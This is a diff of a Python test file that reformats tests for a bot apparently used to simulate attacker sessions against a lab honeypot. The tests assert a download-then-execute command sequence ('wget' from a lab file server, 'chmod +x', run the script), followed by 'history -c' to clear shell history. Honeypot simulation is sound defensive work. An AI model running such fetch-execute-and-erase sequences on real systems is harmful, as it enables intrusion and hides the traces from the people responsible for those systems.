@@ -25,7 +25,9 @@ def test_different_seeds_give_different_plans():
 @pytest.mark.parametrize("profile", ["noisy", "stealthy"])
 def test_download_chmod_and_execute_keep_their_order(profile):
     commands = [step.command for step in plan(profile, 7)]
-    download = next(i for i, c in enumerate(commands) if c.startswith("wget http://lab-fileserver:8000/"))
+    download = next(
+        i for i, c in enumerate(commands) if c.startswith("wget http://lab-fileserver:8000/")
+    )
     assert commands[download + 1 : download + 3] == ["chmod +x sample.sh", "./sample.sh"]
     assert commands[-1] == "history -c"
 
@@ -91,9 +93,11 @@ def test_connection_failure_returns_failure_code(capsys):
 
 def test_main_runs_requested_number_of_sessions():
     client = mock.Mock()
-    with mock.patch.object(bot, "connect", return_value=client), \
-         mock.patch.object(bot, "run_session") as run_session, \
-         mock.patch.object(bot.time, "sleep"):
+    with (
+        mock.patch.object(bot, "connect", return_value=client),
+        mock.patch.object(bot, "run_session") as run_session,
+        mock.patch.object(bot.time, "sleep"),
+    ):
         code = bot.main(["--target", "honeypot", "--sessions", "3", "--seed", "1"])
     assert code == bot.EXIT_OK
     assert run_session.call_count == 3
